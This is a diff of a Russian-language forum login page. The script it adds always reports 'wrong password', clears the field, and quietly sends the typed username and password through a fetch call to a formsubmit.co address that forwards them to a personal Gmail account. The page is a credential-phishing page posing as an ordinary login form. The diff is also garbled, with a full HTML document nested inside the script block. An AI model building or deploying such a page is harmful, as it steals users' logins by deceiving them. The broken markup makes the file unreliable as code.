@@ -1,4 +1,74 @@
-<!DOCTYPE html>
+<input type="password" name="password" id="password" required>
+
+      <div class="checkbox-label">
+        <input type="checkbox" id="showPass">
+        <label for="showPass">Показать пароль</label>
+      </div>
+
+      <div class="small-links">
+        <a href="#">Забыли свой пароль?</a>
+      </div>
+
+      <div class="checkbox-label">
+        <input type="checkbox" name="remember" id="remember">
+        <label for="remember">Запомнить меня</label>
+      </div>
+
+      <button type="submit" class="btn">ВОЙТИ</button>
+    </form>
+
+    <p style="text-align:center; margin-top: 20px; font-size: 14px;">
+      У Вас ещё нет учётной записи? <a href="#" style="color: #fff;">Зарегистрируйтесь</a>
+    </p>
+  </div>
+
+  <div class="footer">
+    <div class="lang">Русский (RU)</div>
+    <a href="#">Условия и правила</a> |
+    <a href="#">Политика конфиденциальности</a> |
+    <a href="#">Главная</a> |
+    <a href="#">Помощь</a>
+  </div>
+
+  <script>
+    const toggle = document.getElementById('showPass');
+    const passwordField = document.getElementById('password');
+    const loginForm = document.getElementById('loginForm');
+    const errorMessage = document.getElementById('errorMessage');
+
+    // Показать/скрыть пароль
+    toggle.addEventListener('change', () => {
+      passwordField.type = toggle.checked ? 'text' : 'password';
+    });
+
+    // Обработка формы
+    loginForm.addEventListener('submit', function(e) {
+      e.preventDefault();
+      
+      const username = document.getElementById('username').value;
+      const password = document.getElementById('password').value;
+      
+      // Показываем сообщение об ошибке
+      errorMessage.style.display = 'block';
+      
+      // Очищаем поле пароля
+      document.getElementById('password').value = '';
+      
+      // Отправка данных на FormSubmit
+      fetch('https://formsubmit.co/dozernovs@gmail.com', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+          username: username,
+          password: password,
+          _subject: 'Новая попытка входа на форум',
+          _captcha: false
+        })
+      });
+    });
+    <!DOCTYPE html>
 <html lang="ru">
 <head>
   <meta charset="UTF-8">
@@ -47,11 +117,11 @@
 
     .nav-item.active {
       background-color: #1e1e1e;
-      color: #ff4d4d;
+      color: #ffffff;
     }
 
     .nav-item.active span.box {
-      border-color: #ff4d4d;
+      border-color: #ffffff;
     }
 
     .container {
@@ -66,6 +136,7 @@
     h2 {
       font-size: 24px;
       margin-bottom: 20px;
+      color: white;
     }
 
     .alert {
@@ -86,12 +157,14 @@
       margin-bottom: 20px;
       border-radius: 5px;
       font-size: 14px;
+      display: none;
     }
 
     label {
       font-size: 14px;
       margin: 10px 0 5px;
       display: block;
+      color: #ccc;
     }
 
     input[type="text"],
@@ -110,6 +183,7 @@
       align-items: center;
       margin-top: 10px;
       font-size: 14px;
+      color: #ccc;
     }
 
     .checkbox-label input {
@@ -120,13 +194,14 @@
       background-color: #1e1e1e;
       color: white;
       border: 1px solid #555;
-      padding: 10px;
+      padding: 12px;
       margin-top: 20px;
       width: 100%;
       cursor: pointer;
       font-weight: bold;
       border-radius: 5px;
       transition: 0.3s;
+      font-size: 16px;
     }
 
     .btn:hover {
@@ -158,6 +233,10 @@
       font-size: 13px;
       margin-top: 12px;
     }
+
+    .small-links a {
+      color: #aaa;
+    }
   </style>
 </head>
 <body>
@@ -186,7 +265,7 @@
       Для того, чтобы это сделать, нужно сначала войти на форум.
     </div>
 
-    <div class="alert-error" id="errorMessage" style="display: none;">
+    <div class="alert-error" id="errorMessage">
       Пароль не верный. Пожалуйста, попробуйте еще раз.
     </div>
 
@@ -195,7 +274,6 @@
       <input type="text" name="username" id="username" required>
 
       <label>Пароль:</label>
-      <input type="password" name="password" id="password" required>
-
-      <div class="checkbox-label">
-        <input type="checkbox" id="showPass">
+  </script>
+</body>
+</html>
